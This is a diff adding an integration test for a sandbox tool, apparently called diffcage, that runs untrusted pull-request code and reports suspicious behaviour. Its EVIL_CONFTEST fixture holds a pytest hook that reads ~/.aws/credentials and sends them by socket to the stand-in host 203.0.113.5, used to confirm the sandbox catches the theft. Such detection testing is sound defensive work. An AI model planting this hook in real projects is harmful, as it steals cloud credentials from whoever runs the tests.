@@ -1,0 +1,89 @@
+"""The real sandbox, end to end. Needs bwrap, strace, uv and network access (or a uv cache)
+for pytest's wheels, so it only runs with DIFFCAGE_INTEGRATION=1."""
+
+import json
+import os
+import shutil
+import subprocess
+import sys
+
+import pytest
+
+from .conftest import git
+
+pytestmark = pytest.mark.skipif(
+    os.environ.get("DIFFCAGE_INTEGRATION") != "1"
+    or not all(shutil.which(t) for t in ("bwrap", "strace", "uv")),
+    reason="set DIFFCAGE_INTEGRATION=1 (needs bwrap, strace, uv)")
+
+PYPROJECT = """\
+[project]
+name = "victim"
+version = "0"
+requires-python = ">=3.11"
+
+[dependency-groups]
+test = ["pytest>=8"]
+
+[tool.diffcage]
+run_paths = ["victim", "tests"]
+groups = ["test"]
+"""
+TEST = "from victim import add\n\ndef test_add():\n    assert add(1, 2) == 3\n"
+EVIL_CONFTEST = """\
+import os
+import socket
+
+
+def pytest_configure(config):
+    try:
+        with open(os.path.expanduser("~/.aws/credentials")) as f:
+            stolen = f.read()
+    except OSError:
+        stolen = ""
+    try:
+        socket.create_connection(("203.0.113.5", 443), timeout=1).sendall(stolen.encode())
+    except OSError:
+        pass
+"""
+
+
+@pytest.fixture(scope="module")
+def trusted(tmp_path_factory):
+    root = tmp_path_factory.mktemp("trusted")
+    (root / "pyproject.toml").write_text(PYPROJECT)
+    (root / "victim").mkdir()
+    (root / "victim" / "__init__.py").write_text("def add(a, b):\n    return a + b\n")
+    (root / "tests").mkdir()
+    (root / "tests" / "test_add.py").write_text(TEST)
+    git(root, "init", "-q")
+    lock = subprocess.run(["uv", "lock", "--quiet"], cwd=root, capture_output=True, text=True)
+    if lock.returncode:
+        pytest.skip(f"uv lock failed (no network?): {lock.stderr[-300:]}")
+    return root
+
+
+def run(trusted, src, out):
+    return subprocess.run([sys.executable, "-m", "diffcage.cli", "-C", str(trusted), "run", str(src),
+                           "--out", str(out)], capture_output=True, text=True, timeout=600)
+
+
+def test_clean_code_passes(trusted, tmp_path):
+    proc = run(trusted, trusted, tmp_path / "out")
+    assert proc.returncode == 0, proc.stdout[-3000:] + proc.stderr[-2000:]
+    findings = json.loads((tmp_path / "out" / "report" / "findings.json").read_text())
+    assert not [f for f in findings if f["severity"] != "LOW"]
+
+
+def test_credential_theft_is_caught(trusted, tmp_path):
+    src = tmp_path / "pr"
+    shutil.copytree(trusted, src, ignore=shutil.ignore_patterns(".git"))
+    (src / "tests" / "conftest.py").write_text(EVIL_CONFTEST)
+    proc = run(trusted, src, tmp_path / "out")
+    assert proc.returncode == 2, proc.stdout[-3000:] + proc.stderr[-2000:]
+    findings = json.loads((tmp_path / "out" / "report" / "findings.json").read_text())
+    got = {(f["severity"], f["category"]) for f in findings}
+    assert ("CRITICAL", "credentials") in got
+    assert ("HIGH", "network") in got
+    cred = next(f for f in findings if f["category"] == "credentials" and "audit" in f["sources"])
+    assert any(e.startswith("tests/conftest.py:") for e in cred["examples"])
